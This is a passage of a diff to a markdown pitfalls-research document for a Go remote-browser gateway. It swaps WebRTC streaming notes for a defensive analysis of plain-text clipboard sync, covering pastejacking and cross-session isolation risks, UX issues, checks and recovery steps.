-| Base64-in-JSON on the WS (v1.0 baseline) | ~33% overhead + JSON marshal per frame | Option B binary frames (Phase 9) | Always vs binary, but only bandwidth-bound on real links |
-| Goroutine/FD leak per WebRTC session | NumGoroutine + UDP sockets climb | Session-bound `sync.Once` teardown (Pitfall 9) | Long-running multi-session servers |
+| ------ | ---------------- | -------------- | ----------------- |
+| Echo storm (bidirectional loop) | WS flooded with identical clipboard messages, idle CPU climbs | Last-synced-value de-dup + origin tag | Immediately once both directions live |
+| Large-payload copy/paste | Session stalls or read-limit closes the socket | Hard ≤1 MiB cap both ways; truncate-with-marker | Copying a big file/log (tens of MB) |
+| Clipboard polling | Constant CDP/JS calls, wasted CPU per session, scales with session count | Event-driven only (paste gesture + page copy event) | Grows linearly with concurrent sessions |
 
 ## Security Mistakes
 
 | Mistake | Risk | Prevention |
-| ------- | ---- | ---------- |
-| WebRTC data channel as a side navigation/fetch path | Bypasses v1.0 SSRF guard | Route all navigation through existing guard; no unguarded channel (Pitfall 10) |
-| New render path injecting remote HTML | Breaks UI-01 (no target HTML in DOM) | Render frames to `<video>`/canvas only; keep `textContent`, no `innerHTML` (Pitfall 10) |
-| Data channel bypassing download quarantine | Exfil/download of blocked content | Downloads stay server-side quarantined; channel carries no file bytes (Pitfall 10) |
-| Second WS writer racing frames/control | Interleaved/corrupt frames, undefined ordering | Absolute single-writer discipline (Pitfall 5) |
-| Trusting client-declared frame type | Type confusion / parse on wrong opcode | Branch on WS opcode (binary vs text), not on payload guessing (Pitfall 5) |
+| --------- | ------------------- | -------------- |
+| Forwarding rich/HTML clipboard | Pastejacking payload hidden behind display text; XSS surface | Plain `text/plain` only in v5.0 |
+| No size cap on server→client push | Memory/DoS via giant clipboard; browser has no read limit | Explicit ≤1 MiB cap on the push |
+| Global (cross-session) clipboard binding | One session reads another's clipboard (INV-5 break) | Per-session context binding; test cross-session isolation |
+| Treating clipboard as safe because "isolated" | Local-clipboard endpoint is the user's real machine (T1204.004) | Accept the native-equivalent residual consciously; log events; defer DLP |
+| Rendering received clipboard as DOM | Target-derived HTML in client DOM (INV-7 break) | Write via `writeText` only; never `innerHTML` |
 
 ## UX Pitfalls
 
 | Pitfall | User Impact | Better Approach |
-| ------- | ----------- | --------------- |
-| Frozen video after loss (no PLI handling) | Screen stuck; looks crashed | RTCP-driven keyframe on PLI/FIR (Pitfall 2) |
-| Hard-switch WS→WebRTC mid-session with a gap | Visible black flash on negotiation | Keep WS feeding until WebRTC `Connected`, then switch (Pitfall 1) |
-| Wrong geometry after resize (frame/control reorder) | Stretched/clipped view | Single-writer FIFO: control-before-frame ordering (Pitfall 5) |
-| No fallback when WebRTC fails to negotiate | Blank screen on restrictive clients | WS/JPEG always-available fallback is mandatory, not optional |
+| --------- | ------------------ | -------------------- |
+| Manual clipboard widget as the primary path | Extra menu + clicks; feels non-native | Gesture-driven seamless sync (localhost secure context) |
+| Confirmation dialog per paste | Friction; violates transparency directive; click-through fatigue | Rely on the platform's own gesture/secure-context gating |
+| One-way clipboard | Users think it's broken (the CRD/Kasm complaint) | Ship + independently verify both directions |
+| Silent failure on permission/focus error | Paste "does nothing", no feedback | Handle rejections; retry-on-focus; log; degrade loudly |
 
 ## "Looks Done But Isn't" Checklist
 
-- [ ] **WebRTC path:** Often missing PLI/FIR keyframe handling — verify `pliCount` in webrtc-internals is answered by `keyFramesEncoded`
-- [ ] **WebRTC teardown:** Often missing goroutine/FD cleanup — verify NumGoroutine + UDP socket count return to baseline after N connect/disconnect cycles
-- [ ] **WebRTC negotiation:** Often missing pre-`Connected` gating — verify no `WriteSample` before Connected (no black screen)
-- [ ] **Binary WS:** Often missing large-frame test — verify a >32 KiB binary frame survives end-to-end (17dbe0c not regressed)
-- [ ] **Binary WS:** Often missing single-writer proof — verify only `writePump` calls `c.Write` and `go test -race` is clean
-- [ ] **Codec adoption:** Often missing the CPU column — verify before/after CPU-ms/frame + concurrent-session ceiling, not just bytes/sec
-- [ ] **Perf harness:** Often missing repeatability — verify a fixed scripted workload yields <10% run-to-run variance after warm-up trim
-- [ ] **Bandwidth claim:** Often missing real-link test — verify under `tc netem` delay/loss, not just localhost
-- [ ] **Invariants:** Often assumed — verify SSRF, download quarantine, no-remote-HTML, single-writer AFTER the rework (Phase 12)
-- [ ] **cgo:** Often silent — verify a `CGO_ENABLED=0` fallback build still links and streams over WS/JPEG
+- [ ] **Paste into page:** verify it fires the site's real `paste` handler (test a contenteditable / paste-intercepting SPA), not just a plain `<input>`.
+- [ ] **Copy from page:** verify text reaches the *local OS clipboard* (paste it into a native app), not just the client JS var.
+- [ ] **Both directions:** verify local→remote AND remote→local independently — the recurring one-way bug.
+- [ ] **Unicode/CRLF:** paste emoji/CJK and multi-line Windows text; verify byte-exact, no doubled newlines.
+- [ ] **Empty & oversize:** empty clipboard is a no-op; a >1 MiB payload truncates/drops without wedging the socket.
+- [ ] **Echo loop:** copy once under both-directions-live; verify exactly one round-trip, no storm.
+- [ ] **Isolation:** SSRF (INV-3), download-quarantine (INV-4), session-isolation (INV-5), single-writer (INV-1), no-target-HTML (INV-7), persistence all re-verified green.
+- [ ] **Both build legs:** `go build ./...` AND `CGO_ENABLED=0 go build ./...` still compile (pure-CDP mechanism, no external binary).
 
 ## Recovery Strategies
 
 | Pitfall | Recovery Cost | Recovery Steps |
-| ------- | ------------- | -------------- |
-| Transcode CPU regression shipped | HIGH | Fall back to WS/JPEG path (coexisting by design); re-run Phase 8 harness; only re-enable codec if it passes |
-| cgo flipped the whole build | MEDIUM | Move codec behind build tag; restore pure-Go `CGO_ENABLED=0` fallback binary; fix CI cross-compile |
-| WebRTC goroutine/FD leak in prod | MEDIUM | Add session-bound `sync.Once` teardown + `pc.Close()`; add leak regression test; roll restart to reclaim |
-| Read-limit regression (17dbe0c) | LOW | Restore `SetReadLimit`; add >32 KiB frame test |
-| Frozen video (no PLI) | LOW | Add RTCP reader + forced-keyframe hook |
-| Broke a v1.0 invariant | HIGH | Revert rework of the affected seam; re-add single-writer/DOM/SSRF/download tests before re-attempting |
+| --------- | --------------- | -------------- |
+| Echo storm shipped | MEDIUM | Add last-synced-value de-dup + origin tag; add a regression test that copies once and asserts a single round-trip |
+| Paste doesn't fire site handlers (used InsertText) | MEDIUM | Switch to seed+Ctrl+V dispatch; re-test contenteditable |
+| One-way only in production | MEDIUM | Build the missing direction; add the both-directions checklist as a gate |
+| Cross-session clipboard leak | HIGH | Move binding/seed to per-session context; add cross-session isolation test; audit shared-mode |
+| Pastejacking incident | HIGH (process) | Bring forward the DLP milestone; add content policy/audit; the v5.0 accepted-residual doc already flags the seam |
 
 ## Pitfall-to-Phase Mapping
 
 | Pitfall | Prevention Phase | Verification |
-| ------- | ---------------- | ------------ |
-| 1 WriteSample-before-negotiation silent drop | Phase 11 | Gate on `OnConnectionStateChange==Connected`; no black screen; `packetsSent>0` |
-| 2 No RTCP drain / no keyframe-on-demand | Phase 11 | RTCP reader goroutine; PLI answered by keyframe (webrtc-internals) |
-| 3 Transcode-cost trap | Phase 8 (gate) → 10/11 | Before/after CPU-ms/frame + session ceiling; adopt only if net win |
-| 4 cgo build complexity | Phase 10/11 | `CGO_ENABLED=0` fallback build still links + streams; build tag isolates cgo |
-| 5 Binary/JSON interleave & ordering | Phase 9 | Single `c.Write` caller; `-race` clean; correct geometry after resize |
-| 6 Read-limit regression (17dbe0c) | Phase 9 (test in 12) | >32 KiB frame E2E survives |
-| 7 Wrong-metric / no baseline | Phase 8 | Fixed workload; per-path metrics; <10% variance |
-| 8 localhost vs real network; GC/warm-up | Phase 8 | Metrics labeled localhost-valid vs netem; warm-up trimmed; percentiles |
-| 9 PeerConnection/encoder/RTCP leaks | Phase 11 (test in 12) | Goroutine+FD return to baseline over N cycles |
-| 10 Invariant preservation | Phase 12 | SSRF, download quarantine, no-remote-HTML, single-writer re-verified post-rework |
+| --------- | ---------------- | --------------------------------- |
+| 1 — Pastejacking residual | Phase C (text/plain + log seam) + Phase E (accept in security review) | Security review records it as an accepted, native-equivalent residual; only text/plain crosses |
+| 2 — Clipboard API gating (gesture/focus/permission) | Phase B + Phase C | Paste rides real gesture; write retries on focus; no `NotAllowedError`/"not focused" in console during E2E |
+| 3 — Headless clipboard limits | Phase B (seed+Ctrl+V) + Phase C (copy hook) | Contenteditable paste fires site handler; copy works headless; both build legs compile |
+| 4 — Normalization & bounds | Phase A (bounds) + Phase D (normalize) | Unicode/CRLF byte-exact; empty no-op; >1 MiB truncates/drops without wedge |
+| 5 — Feedback loops & races | Phase D | Copy once → exactly one round-trip; no idle CPU climb |
+| 6 — Isolation invariant regression | Phase E (INV-1 from Phase C) | INV-1/3/4/5/7 + persistence re-verified; cross-session isolation test passes |
 
 ## Sources
 
-- pion/webrtc `track_local_static.go` (master, ≈ v4) — `WriteSample` returns `nil` when `packetizer==nil` (pre-Bind); packetizer built in `Bind`; `WriteRTP`→`writeStream.WriteRTP`. https://raw.githubusercontent.com/pion/webrtc/master/track_local_static.go
-- pion/webrtc RTCP feedback / PLI-FIR handling — `RTPSender.Read` drains RTCP; `MediaEngine` must register `RTCPFeedback{nack/pli, ccm/fir}`; app calls encoder `ForceKeyFrame()` (pion is transport-only, no encoder). Verified via pion examples + community docs (github.com/pion/webrtc examples, go.dev pion docs).
-- coder/websocket v1.8.15 — default 32 KiB read limit; `SetReadLimit`. Confirmed in-repo: `internal/server/websocket.go` `c.SetReadLimit(1 << 20)` with explanatory comment; fix commit `17dbe0c`.
-- GlassGate source (in-repo, respected integration points): `internal/server/websocket.go` (single-writer `writePump`, wire format, read limit), `internal/stream/screencast.go` (CDP ack-first frame loop, latest-wins mailbox, `sync.Once` idempotent stop bound to `sess.Context()`), `web/client.js` (canvas draw, `binaryType="arraybuffer"`, `textContent`-only / UI-01), `go.mod` (pure-Go dep set, go 1.26).
-- Go stdlib `image/jpeg` (encode/decode) and `golang.org/x/image/webp` (decode-only) — basis for the pure-Go vs cgo codec analysis (Pitfall 4).
+- MITRE ATT&CK T1204.004 User Execution: Malicious Copy and Paste: https://attack.mitre.org/techniques/T1204/004/
+- Pastejacking / clipboard hijacking (technique, fake-CAPTCHA PowerShell injection): HackTricks https://hacktricks.wiki/en/generic-methodologies-and-resources/phishing-methodology/clipboard-hijacking.html ; Truesec https://www.truesec.com/hub/blog/threat-actors-paste-jacking-remote-code-execution ; Palo Alto LiveCommunity detection https://live.paloaltonetworks.com/t5/community-blogs/detection-of-pastejacking-social-engineering-tactics/ba-p/1247439
+- MDN `Clipboard.readText()` (secure-context + security requirements) https://developer.mozilla.org/en-US/docs/Web/API/Clipboard/readText ; `Clipboard.writeText()` https://developer.mozilla.org/en-US/docs/Web/API/Clipboard/writeText ; Clipboard API security considerations (transient activation / permissions): https://developer.mozilla.org/en-US/docs/Web/API/Clipboard_API
+- web.dev "Unblocking clipboard access" (async model, permission auto-prompt, `execCommand` legacy): https://web.dev/articles/async-clipboard
+- "Document is not focused" DOMException on `readText` (Chrome `hasFocus` gating): https://stackoverflow.com/questions/79538731/ ; https://stackoverflow.com/questions/69425289/ ; Cypress focus/clipboard issue https://github.com/cypress-io/cypress/issues/18198 ; Chromium tracker https://issues.chromium.org/issues/40836365
+- "One-way clipboard" real-world failure reports: Chrome Remote Desktop https://support.google.com/chrome/thread/275918447 ; Kasm https://github.com/kasmtech/workspaces-issues/issues/85
+- noVNC clipboard protocol primitives (`clipboard` event + `clipboardPasteFrom`): https://novnc.com/noVNC/docs/API.html ; Apache Guacamole clipboard UX/privacy https://guacamole.apache.org/doc/gug/using-guacamole.html
+- Cameyo HTML5 clipboard (HTTPS-required, text-only, consent): https://helpcenter.cameyo.com/support/solutions/articles/80000212618-clipboard-support-in-html5-sessions ; https://helpcenter.cameyo.com/support/solutions/articles/80001061605-re-enabling-copy-paste-feature-if-blocked
+- GlassGate internals: `docs/ARCHITECTURE.md` (numbered invariants INV-1/3/4/5/7, persistence), `.planning/codebase/MAP.md` (seams + O26-B 1 MiB budget), `.planning/research/STACK.md` (headless CDP clipboard mechanism, grades HIGH), `internal/server/websocket.go` (`controlMessage`/`readLoop`/`session.Send`/`SetReadLimit(1<<20)`), `internal/input/keyboard.go` (`InputInsertText`).
 
 ---
-*Pitfalls research for: streaming performance + binary WS + codec + WebRTC on a Go remote-browser gateway*
-*Researched: 2026-07-05*
+*Pitfalls research for: bidirectional plain-text clipboard sync in a server-side RBI gateway*
+*Researched: 2026-07-09*
